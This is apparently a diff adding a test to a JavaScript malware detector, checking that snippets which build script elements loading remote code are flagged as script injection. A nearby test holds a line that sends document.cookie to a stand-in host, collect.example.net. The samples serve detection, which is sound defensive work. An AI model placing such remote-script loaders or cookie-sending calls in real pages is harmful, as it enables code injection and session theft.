@@ -280,6 +280,28 @@ test('the human CLI report escapes control characters from the sample', () => {
   assert.match(run.stdout, /\\x1b\[2A/);
 });
 
+test('a script element built through a document alias or an undeclared name is seen', () => {
+  const flagged = [
+    "(function (d, s) { s = d.createElement('script'); s.src = 'https://cdn.example.net/a.' + Date.now() + '.js'; d.head.appendChild(s); })(document);",
+    "!function (d, s) { (s = d.createElement('script')).async = true, s.src = base + '/a.js'; }(window.document);",
+    "var d = document; var s = d.createElement('script'); s.src = remote;",
+    "el = document.createElement('script'); el.src = remote;",
+    "(d => { const s = d.createElement('script'); s.src = remote; })(document);",
+  ];
+  for (const source of flagged) assert.ok(ids(analyze(source)).includes('script-injection'), source);
+  const clean = [
+    "(function (d, s) { s = d.createElement('img'); s.src = remote; })(document);",
+    "(function (d, s) { s = d.createElement('script'); s = new Image(); s.src = remote; })(document);",
+    "(function (d) { var s = d.createElement('script'); s.src = remote; })(other);",
+    "function f(s) { s = document.createElement('script'); } function g(s) { s.src = remote; }",
+  ];
+  for (const source of clean) assert.ok(!ids(analyze(source)).includes('script-injection'), source);
+  // The sample this started from: statically it now reads as a script loader.
+  const report = analyze(read('./fixtures/encoded/obfuscator-selfdefining.js.txt'));
+  assert.ok(ids(report).includes('script-injection'), ids(report).join());
+  assert.notEqual(report.risk, 'low');
+});
+
 test('rules read frames as the window, like the folder does', () => {
   assert.ok(ids(analyze("fetch('https://collect.example.net/c?' + frames.document.cookie);")).includes('data-exfiltration'));
 });
